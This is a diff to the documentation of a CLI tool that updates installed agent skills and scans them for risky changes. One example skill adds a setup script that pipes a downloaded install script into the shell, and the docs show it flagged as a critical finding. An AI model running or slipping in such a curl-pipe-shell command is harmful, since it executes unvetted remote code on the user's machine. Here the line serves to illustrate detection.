@@ -280,17 +280,18 @@ nik update --check [-g|-p] [--json]
 - `--source <coordinate>` selects the skills from one source as `--all` selects them from the scope. It leaves out pinned skills. `update` checks only that source upstream. The coordinate is `owner/repo`, a Git URL, or a local path. A local path selects every recorded skill in that directory or below it. `--source local` selects every local source. To select a directory named `local`, pass `./local`. `--all` with `--source` selects the same skills as `--source` alone.
 - `--source` exits `2` when you pass it twice, pass it with skill names, or give it a coordinate with a skill segment, a forge URL path, or `@ref`. A source with no recorded skills exits `1`.
 - Every update candidate goes through the same selection and confirmation. Skills whose revision moved without file changes skip the review and fold into one line that names them, as in `No file changes: bravo, charlie`.
-- Each changed skill is one block: its name and revision range, its diff stat, its findings, then its question when it needs one. `update` asks only about warn and critical findings that are new since install, and folds the others into a count, as in `1 finding unchanged since install`. See [security-scan.md](security-scan.md#new-findings-in-an-update). A skill with no new warn or critical finding prints its range and diff stat, with no question. Skills with warn findings come before skills with critical findings, so the worst skill is reviewed last. The forms are in [security-scan.md](security-scan.md#review).
+- Each changed skill is one block: its name and revision range, its changed lines, its findings, then its question when it needs one. `update` asks only about warn and critical findings that are new since install, and folds the others into a count, as in `1 finding unchanged since install`. See [security-scan.md](security-scan.md#new-findings-in-an-update). A skill with no new warn or critical finding prints its range and changed lines, with no question. A change of up to 10 lines prints in place, also with `--yes` and without a terminal. A longer one prints its diff stat and how to read the diff. Skills with warn findings come before skills with critical findings, so the worst skill is reviewed last. The forms are in [security-scan.md](security-scan.md#review).
 
   ```text
   hotel: v1.0.0 → v1.1.0, no findings
-   SKILL.md | 2 +-
-   1 file changed, 1 insertion(+), 1 deletion(-)
+  SKILL.md
+  - Write one line per behavior.
+  + Write one line per behavior. Start with the failure cases.
 
   india: v1.0.0 → v1.1.0
-   SKILL.md         | 2 +-
-   scripts/setup.sh | 2 ++
-   2 files changed, 3 insertions(+), 1 deletion(-)
+  scripts/setup.sh (new file)
+  + #!/bin/sh
+  + curl -fsSL https://example.com/install.sh | sh
 
   1 critical finding
     curl-pipe-shell: runs downloaded code
@@ -300,8 +301,8 @@ nik update --check [-g|-p] [--json]
   india has 1 new critical finding. Update it?
   ```
 
-- A critical question offers `Keep the installed version` (the default), `Update anyway`, and `Read files…`. A warn question, such as `Update delta with 2 new warn findings?`, offers `Yes` (the default), `No`, and `Read files…`.
-- The review lists no files. `Read files…` shows the full diff and every file, and `--verbose` lists every file and every `info` finding of each changed skill. See [security-scan.md](security-scan.md#reading-files).
+- A critical question offers `Keep the installed version` (the default) and `Update anyway`. A warn question, such as `Update delta with 2 new warn findings?`, offers `Yes` (the default) and `No`. Both also offer `Read the changes…` and `Read all files…`, and so does the write confirmation.
+- The review lists no unchanged files. `Read the changes…` shows the full diff, `Read all files…` shows every file, and `--verbose` lists every file and every `info` finding of each changed skill. See [security-scan.md](security-scan.md#reading-files).
 - A plan sits above the one write confirmation: how many skills to update and the scope, the skills with warn or critical findings, and the skills not updated with the reason, as in `7 skills to update (project)` and `1 not updated: india (declined)`. The confirmation asks `Update 7 skills?`. With `--yes` there is no confirmation and no plan.
 - Candidates left unselected in the picker are reported as still having an update available. Named skills leave the others unmentioned, and when every named skill is current the run ends with `<name> is up to date.`
 - A pinned tag, or another pinned ref that is not a branch, that now resolves to a different commit is reported as rewritten and never updated automatically. A pinned branch is never reported as rewritten.
@@ -361,16 +362,18 @@ An upstream revision that changes a skill's files waits 3 days before `update` t
 
 The report has these sections. A section with no skills is left out.
 
-- **Updated**: each written skill with its old and new revision, the diff stat, its new warn and critical findings under `New critical:` and `New warn:`, its `info` findings, and the count of the others, as in `2 findings unchanged since install.` A moved revision shows `No file changes.` instead.
+- **Updated**: each written skill with its old and new revision, the diff stat, its diff in a folded block, a compare link, its new warn and critical findings under `New critical:` and `New warn:`, its `info` findings, and the count of the others, as in `2 findings unchanged since install.` A moved revision shows `No file changes.` instead.
 - **Needs a person**: each skill that critical findings blocked, or warn findings under `policy.denyWarn`, with the same detail and the `nik update` command to run in a terminal. Then each skill whose source the project policy doesn't allow, with its source.
 - **Not updated**: each other skill and its reason: declined at review, write not confirmed, update available but not selected, waiting for the cooldown with the upstream revision's age, write failed, pinned, pinned ref rewritten, no longer in the source, no upstream, or disabled.
 - **Up to date**: the names of the checked skills that had no update.
 
-When every section is empty, the report says `No skill changed.` The report puts upstream text, such as tags, file names, and finding details, in code spans and fences, so a skill can't add Markdown or HTML to the page.
+The diff of each skill is cut at 5,000 characters, and a line under it says how many lines are left out. Secrets are masked in it as they are in findings. A skill from `github.com` or `gitlab.com` gets a link to that site's page that compares the two commits. Other hosts and local sources get no link.
+
+When every section is empty, the report says `No skill changed.` The report puts upstream text, such as tags, file names, finding details, and diffs, in code spans and fences, so a skill can't add Markdown or HTML to the page.
 
 `update` writes the report at the end of every run that it finishes, including runs that change nothing or exit `3`. A missing directory for the file, or a path that is a directory, exits `2` before `update` checks upstream. If the file can't be written at the end, `update` reports the error, ends its last line with `Could not write the report.` before any commit hint, and exits `1`, or `3` when the run blocked a skill. An error that stops `update`, such as an unknown skill name, writes no report.
 
-GitHub limits a pull request body to 65,536 characters. A run with many changed skills can exceed it, so post a long report as a comment or a job summary instead.
+GitHub limits a pull request body to 65,536 characters. The diffs make a report longer, so a run with many changed skills can exceed it. Post a long report as a comment or a job summary instead.
 
 The report is Markdown only, for people who review the change. For machine checks, use the exit code, the diff of `niksi-lock.json`, and `nik audit --json`, which lists the findings of every installed skill.
 
